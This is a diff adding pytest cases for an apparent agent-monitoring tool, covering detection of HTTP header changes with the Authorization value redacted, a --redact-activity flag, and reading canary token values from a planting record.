+        head = b"GET / HTTP/1.1\r\nHost: x\r\nAuthorization: Bearer placeholder\r\nContent-Length: 0\r\nX-New: 1\r\n\r\n"
+        assert rt.header_changes(agent, head) == [{"header": "X-New", "change": "added", "to": "1"}]
+        assert rt.header_changes(agent, b"GET / HTTP/1.1\r\nHost: x\r\n\r\n") == [
+            {"header": "Authorization", "change": "removed", "from": "[redacted]"}]
+
+
+def test_redact_activity(scenario, monkeypatch):
+    if scenario == "happy":
+        assert s.redact_activity(s.parse_args(["claude", "--redact-activity"])) is True
+    elif scenario == "sad":  # off without a word of it; --no-redact-activity wins over a default of true
+        assert s.redact_activity(s.parse_args(["claude"])) is False
+        a = s.parse_args(["claude", "--no-redact-activity"])
+        a.redact_activity_default = True
+        assert s.redact_activity(a) is False
+    else:  # your default alone; a value that is not true is off
+        a = s.parse_args(["claude"])
+        a.redact_activity_default = True
+        assert s.redact_activity(a) is True
+        a.redact_activity_default = "yes"
+        assert s.redact_activity(a) is False
+
+
+def test_canary_token_values(scenario, monkeypatch, tmp_path):
+    a = s.parse_args(["claude"])
+    a.run_id = "run-redact-1"
+    canary = s.load_canary_module()
+    monkeypatch.setattr(s, "load_canary_module", lambda: canary)
+    if scenario == "happy":  # the tokens of the run's canaries, from the record planting wrote
+        monkeypatch.setattr(canary, "read_json",
+                            lambda path: {"canaries": [{"tokens": {"a": "tok-one-0001", "b": "tok-two-0002"}}]})
+        assert s.canary_token_values(a) == ["tok-one-0001", "tok-two-0002"]
+    elif scenario == "sad":  # no record: none; never an error
+        monkeypatch.setattr(canary, "read_json", lambda path: None)
+        assert s.canary_token_values(a) == []
+        monkeypatch.setattr(canary, "read_json", lambda path: (_ for _ in ()).throw(OSError("gone")))
+        assert s.canary_token_values(a) == []
+    else:  # entries without tokens, tokens that are no text
+        monkeypatch.setattr(canary, "read_json",
+                            lambda path: {"canaries": [{"tokens": None}, "x", {"tokens": {"a": 5}}]})
+        assert s.canary_token_values(a) == []
